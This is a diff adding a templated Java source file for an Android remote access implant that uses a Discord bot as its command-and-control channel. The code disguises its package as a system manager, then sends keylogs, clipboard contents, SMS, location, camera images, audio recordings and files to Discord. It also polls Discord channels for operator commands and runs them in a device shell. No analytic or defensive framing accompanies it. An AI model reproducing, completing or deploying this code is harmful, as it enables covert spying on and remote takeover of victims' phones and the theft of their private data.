@@ -1,0 +1,411 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.os.Build;
+import java.io.*;
+import java.net.*;
+import java.util.UUID;
+import java.util.concurrent.*;
+import java.util.concurrent.locks.ReentrantLock;
+import javax.net.ssl.HttpsURLConnection;
+
+public class Exfil {
+    private static final String DC_TOKEN = "{{ config.dc_bot_token | default('') }}";
+    private static final String DC_GUILD = "{{ config.dc_guild_id | default('0') }}";
+    private static final String DC_OPERATOR_ROLE = "{{ config.dc_operator_role | default('') }}";
+    private static final String BOUNDARY = "DCBnd8b4f6a1e";
+    private static final int POLL_INTERVAL = {{ config.dc_poll_interval | default(3) }} * 1000;
+
+    private static final ReentrantLock initLock = new ReentrantLock();
+    private static volatile String sessionId;
+    private static volatile boolean identified = false;
+    private static volatile long lastMsgId = 0;
+
+    private static String chGeneral = "";
+    private static String chShell = "";
+    private static String chKeylog = "";
+    private static String chScreenshots = "";
+    private static String chAudio = "";
+    private static String chFiles = "";
+    private static String category = "";
+
+    private static final ExecutorService pool = Executors.newFixedThreadPool(2);
+
+    public static String getSessionId() { return sessionId; }
+
+    public static boolean connect() {
+        if (identified) return true;
+        initLock.lock();
+        try {
+            if (identified) return true;
+            if (sessionId == null)
+                sessionId = UUID.randomUUID().toString().replace("-", "").substring(0, 12) + "_android";
+            String hostname = Build.MODEL.replaceAll("[^A-Za-z0-9\\-_]", "_").toLowerCase();
+            if (!setupChannels(hostname)) return false;
+
+            String msg = "**:satellite: Android Implant Connected**\n"
+                + "```\nDevice: " + Build.MODEL
+                + "\nSDK: " + Build.VERSION.SDK_INT
+                + "\nID: " + sessionId + "\n```";
+            if (!DC_OPERATOR_ROLE.isEmpty())
+                msg += "\n*Channels private — operator role only.*";
+            sendToChannel(chGeneral, msg);
+            identified = true;
+            return true;
+        } catch (Exception e) {
+            return false;
+        } finally {
+            initLock.unlock();
+        }
+    }
+
+    public static void close() { identified = false; }
+
+    public static void send(String tag, byte[] data) {
+        pool.submit(() -> {
+            try { doSend(tag, data); } catch (Exception ignored) {}
+        });
+    }
+
+    public static void send(String tag, String text) {
+        try { send(tag, text.getBytes("UTF-8")); } catch (Exception ignored) {}
+    }
+
+    public static void sendFile(String tag, File file) {
+        try {
+            byte[] data = readFileBytes(file);
+            if (data != null) send(tag, data);
+        } catch (Exception ignored) {}
+    }
+
+    private static void doSend(String tag, byte[] data) throws Exception {
+        if (tag == null || data == null || data.length == 0) return;
+
+        if (tag.equals("KEYLOG") || tag.equals("CLIPBOARD")) {
+            sendTextChunked(chKeylog, tag, data);
+            return;
+        }
+        if (tag.equals("RECON") || tag.equals("SMS")
+            || tag.equals("LOCATION") || tag.equals("DEBUG") || tag.equals("IDENT")) {
+            sendTextChunked(chGeneral, tag, data);
+            return;
+        }
+
+        if (tag.equals("SCREENSHOT") || tag.equals("WEBCAM") || tag.equals("CAMERA")) {
+            boolean isPng = data.length > 4 && data[0] == (byte)0x89 && data[1] == (byte)0x50;
+            boolean isJpg = data.length > 2 && data[0] == (byte)0xFF && data[1] == (byte)0xD8;
+            String ext = isPng ? ".png" : isJpg ? ".jpg" : ".bmp";
+            String mime = isPng ? "image/png" : isJpg ? "image/jpeg" : "image/bmp";
+            uploadFile(chScreenshots, tag.toLowerCase() + ext, mime, data,
+                "📸 " + tag + " (" + (data.length / 1024) + " KB)");
+            return;
+        }
+
+        if (tag.equals("AUDIO")) {
+            uploadFile(chAudio, "audio.m4a", "audio/mp4", data, "🎤 Audio Recording");
+            return;
+        }
+
+        if (tag.equals("FILE")) {
+            String fname = "exfil.bin";
+            byte[] fileData = data;
+            String s = new String(data, 0, Math.min(data.length, 256), "UTF-8");
+            int nl = s.indexOf('\n');
+            if (nl > 0) {
+                String path = s.substring(0, nl);
+                int sep = Math.max(path.lastIndexOf('/'), path.lastIndexOf('\\'));
+                fname = sep >= 0 && sep < path.length() - 1 ? path.substring(sep + 1) : path;
+                fileData = new byte[data.length - nl - 1];
+                System.arraycopy(data, nl + 1, fileData, 0, fileData.length);
+            }
+            uploadFile(chFiles, fname, "application/octet-stream", fileData,
+                "📁 " + fname + " (" + (fileData.length / 1024) + " KB)");
+            return;
+        }
+
+        uploadFile(chFiles, tag.toLowerCase() + ".bin", "application/octet-stream", data, tag);
+    }
+
+    private static void sendTextChunked(String channelId, String tag, byte[] data) throws Exception {
+        if (channelId.isEmpty()) channelId = chGeneral;
+        String text = new String(data, "UTF-8");
+        int chunk = 1800;
+        boolean first = true;
+        for (int pos = 0; pos < text.length(); pos += chunk) {
+            String part = text.substring(pos, Math.min(pos + chunk, text.length()));
+            String msg = first ? "**[" + tag + "]**\n```\n" + part + "\n```"
+                               : "```\n" + part + "\n```";
+            first = false;
+            sendToChannel(channelId, msg);
+            if (pos + chunk < text.length()) Thread.sleep(600);
+        }
+    }
+
+    public static String pollCmd() {
+        try {
+            if (!connect()) return null;
+            if (chGeneral.isEmpty()) return null;
+
+            String path;
+            if (lastMsgId > 0)
+                path = "/api/v10/channels/" + chGeneral + "/messages?after=" + lastMsgId + "&limit=10";
+            else
+                path = "/api/v10/channels/" + chGeneral + "/messages?limit=1";
+
+            String resp = dcGet(path);
+            if (resp == null || resp.isEmpty()) return null;
+
+            int pos = 0;
+            while (true) {
+                int idx = resp.indexOf("\"id\":\"", pos);
+                if (idx < 0) break;
+                long v = parseLong(resp, idx + 6);
+                if (v > lastMsgId) lastMsgId = v;
+                pos = idx + 6;
+            }
+
+            StringBuilder cmds = new StringBuilder();
+            int scan = 0;
+            while (true) {
+                int ci = resp.indexOf("\"content\":\"", scan);
+                if (ci < 0) break;
+                String content = extractJsonString(resp, ci + 11);
+
+                boolean isBot = false;
+                int regionStart = Math.max(0, ci - 500);
+                int botIdx = resp.lastIndexOf("\"bot\":", ci);
+                if (botIdx >= regionStart) {
+                    int bv = botIdx + 6;
+                    while (bv < resp.length() && resp.charAt(bv) == ' ') bv++;
+                    if (bv + 4 <= resp.length() && resp.substring(bv, bv + 4).equals("true"))
+                        isBot = true;
+                }
+
+                if (!isBot && content != null && !content.isEmpty()) {
+                    String cmd = content.startsWith("/") ? content.substring(1) : content;
+                    if (cmd.startsWith("shell ")) {
+                        shellExec(cmd.substring(6));
+                    } else if (cmd.equals("shell")) {
+                        sendToChannel(chShell, "[cwd] /");
+                    } else {
+                        if (cmds.length() > 0) cmds.append("\n");
+                        cmds.append(cmd);
+                    }
+                }
+                scan = ci + 11;
+            }
+
+            String result = cmds.toString().trim();
+            return result.isEmpty() ? null : result;
+        } catch (Exception e) {
+            return null;
+        }
+    }
+
+    private static void shellExec(String cmd) {
+        try {
+            Process p = Runtime.getRuntime().exec(new String[]{"/system/bin/sh", "-c", cmd});
+            boolean done = p.waitFor(15, TimeUnit.SECONDS);
+            String out = streamToString(p.getInputStream());
+            String err = streamToString(p.getErrorStream());
+            if (!done) p.destroyForcibly();
+            String result = out;
+            if (!err.isEmpty()) result += (result.isEmpty() ? "" : "\n") + err;
+            if (result.isEmpty()) result = "(no output)";
+            sendToChannel(chShell, "```\n" + result + "\n```");
+        } catch (Exception e) {
+            sendToChannel(chShell, "[shell] error: " + e.getMessage());
+        }
+    }
+
+    private static boolean setupChannels(String hostname) throws Exception {
+        String catName = hostname.length() > 30 ? hostname.substring(0, 30) : hostname;
+        catName = catName.replaceAll("[^a-z0-9\\-_]", "-") + "-android";
+
+        category = createChannel(catName, 4, null);
+        if (category.isEmpty()) return false;
+        Thread.sleep(300);
+
+        chGeneral     = createChannel("general",     0, category);  Thread.sleep(300);
+        chShell       = createChannel("shell",       0, category);  Thread.sleep(300);
+        chKeylog      = createChannel("keylog",      0, category);  Thread.sleep(300);
+        chScreenshots = createChannel("screenshots", 0, category);  Thread.sleep(300);
+        chAudio       = createChannel("audio",       0, category);  Thread.sleep(300);
+        chFiles       = createChannel("files",       0, category);
+
+        return !chGeneral.isEmpty();
+    }
+
+    private static String createChannel(String name, int type, String parentId) throws Exception {
+        StringBuilder body = new StringBuilder();
+        body.append("{\"name\":\"").append(name).append("\",\"type\":").append(type);
+        if (parentId != null && !parentId.isEmpty())
+            body.append(",\"parent_id\":\"").append(parentId).append("\"");
+
+        if (!DC_OPERATOR_ROLE.isEmpty()) {
+            body.append(",\"permission_overwrites\":[");
+            body.append("{\"id\":\"").append(DC_GUILD).append("\",\"type\":0,\"allow\":\"0\",\"deny\":\"1024\"},");
+            body.append("{\"id\":\"").append(DC_OPERATOR_ROLE).append("\",\"type\":0,\"allow\":\"84992\",\"deny\":\"0\"}");
+            body.append("]");
+        }
+        body.append("}");
+
+        String resp = dcPost("/api/v10/guilds/" + DC_GUILD + "/channels", body.toString());
+        if (resp == null) return "";
+        return extractField(resp, "id");
+    }
+
+    private static void sendToChannel(String channelId, String text) {
+        if (channelId == null || channelId.isEmpty()) return;
+        try {
+            if (text.length() > 1900) text = text.substring(0, 1900) + "\n...(truncated)";
+            String escaped = jsonEscape(text);
+            String body = "{\"content\":\"" + escaped + "\"}";
+            dcPost("/api/v10/channels/" + channelId + "/messages", body);
+        } catch (Exception ignored) {}
+    }
+
+    private static void uploadFile(String channelId, String filename, String mime,
+                                    byte[] data, String caption) throws Exception {
+        if (channelId == null || channelId.isEmpty()) channelId = chFiles;
+        if (channelId.isEmpty()) channelId = chGeneral;
+
+        ByteArrayOutputStream buf = new ByteArrayOutputStream();
+        String pre = "";
+        if (caption != null && !caption.isEmpty()) {
+            pre = "--" + BOUNDARY + "\r\n"
+                + "Content-Disposition: form-data; name=\"content\"\r\n\r\n"
+                + (caption.length() > 500 ? caption.substring(0, 500) : caption) + "\r\n";
+        }
+        pre += "--" + BOUNDARY + "\r\n"
+            + "Content-Disposition: form-data; name=\"files[0]\"; filename=\"" + filename + "\"\r\n"
+            + "Content-Type: " + mime + "\r\n\r\n";
+
+        buf.write(pre.getBytes("UTF-8"));
+        buf.write(data);
+        buf.write(("\r\n--" + BOUNDARY + "--\r\n").getBytes("UTF-8"));
+
+        URL url = new URL("https://discord.com/api/v10/channels/" + channelId + "/messages");
+        HttpsURLConnection c = (HttpsURLConnection) url.openConnection();
+        c.setRequestMethod("POST");
+        c.setDoOutput(true);
+        c.setRequestProperty("Authorization", "Bot " + DC_TOKEN);
+        c.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + BOUNDARY);
+        c.setConnectTimeout(15000);
+        c.setReadTimeout(15000);
+        byte[] bodyBytes = buf.toByteArray();
+        OutputStream os = c.getOutputStream();
+        os.write(bodyBytes);
+        os.flush();
+        os.close();
+        c.getResponseCode();
+        c.disconnect();
+    }
+
+    private static String dcGet(String path) throws Exception {
+        URL url = new URL("https://discord.com" + path);
+        HttpsURLConnection c = (HttpsURLConnection) url.openConnection();
+        c.setRequestMethod("GET");
+        c.setRequestProperty("Authorization", "Bot " + DC_TOKEN);
+        c.setConnectTimeout(10000);
+        c.setReadTimeout(10000);
+        if (c.getResponseCode() != 200) { c.disconnect(); return null; }
+        String r = streamToString(c.getInputStream());
+        c.disconnect();
+        return r;
+    }
+
+    private static String dcPost(String path, String jsonBody) throws Exception {
+        URL url = new URL("https://discord.com" + path);
+        HttpsURLConnection c = (HttpsURLConnection) url.openConnection();
+        c.setRequestMethod("POST");
+        c.setDoOutput(true);
+        c.setRequestProperty("Authorization", "Bot " + DC_TOKEN);
+        c.setRequestProperty("Content-Type", "application/json");
+        c.setConnectTimeout(15000);
+        c.setReadTimeout(15000);
+        byte[] body = jsonBody.getBytes("UTF-8");
+        OutputStream os = c.getOutputStream();
+        os.write(body);
+        os.flush();
+        os.close();
+        int code = c.getResponseCode();
+        String resp = null;
+        if (code >= 200 && code < 300) {
+            resp = streamToString(c.getInputStream());
+        }
+        c.disconnect();
+        return resp;
+    }
+
+    private static String streamToString(InputStream is) throws Exception {
+        ByteArrayOutputStream buf = new ByteArrayOutputStream();
+        byte[] tmp = new byte[4096];
+        int n;
+        while ((n = is.read(tmp)) > 0) buf.write(tmp, 0, n);
+        return buf.toString("UTF-8").trim();
+    }
+
+    private static byte[] readFileBytes(File f) {
+        try (FileInputStream fis = new FileInputStream(f)) {
+            byte[] buf = new byte[(int) f.length()];
+            fis.read(buf);
+            return buf;
+        } catch (Exception e) { return null; }
+    }
+
+    private static String jsonEscape(String s) {
+        StringBuilder sb = new StringBuilder(s.length() + 32);
+        for (int i = 0; i < s.length(); i++) {
+            char ch = s.charAt(i);
+            if (ch == '"') sb.append("\\\"");
+            else if (ch == '\\') sb.append("\\\\");
+            else if (ch == '\n') sb.append("\\n");
+            else if (ch == '\r') {}
+            else if (ch < 0x20) {}
+            else sb.append(ch);
+        }
+        return sb.toString();
+    }
+
+    private static long parseLong(String s, int start) {
+        long v = 0;
+        int i = start;
+        while (i < s.length() && (s.charAt(i) < '0' || s.charAt(i) > '9')) i++;
+        while (i < s.length() && s.charAt(i) >= '0' && s.charAt(i) <= '9') {
+            v = v * 10 + (s.charAt(i) - '0');
+            i++;
+        }
+        return v;
+    }
+
+    private static String extractJsonString(String s, int start) {
+        StringBuilder sb = new StringBuilder();
+        int i = start;
+        while (i < s.length()) {
+            char c = s.charAt(i);
+            if (c == '\\' && i + 1 < s.length()) {
+                char next = s.charAt(i + 1);
+                if (next == 'n') sb.append('\n');
+                else if (next == 't') sb.append('\t');
+                else sb.append(next);
+                i += 2;
+            } else if (c == '"') {
+                break;
+            } else {
+                sb.append(c);
+                i++;
+            }
+        }
+        return sb.toString();
+    }
+
+    private static String extractField(String json, String key) {
+        String pat = "\"" + key + "\":\"";
+        int idx = json.indexOf(pat);
+        if (idx < 0) return "";
+        int start = idx + pat.length();
+        int end = json.indexOf("\"", start);
+        if (end < 0) return "";
+        return json.substring(start, end);
+    }
+}
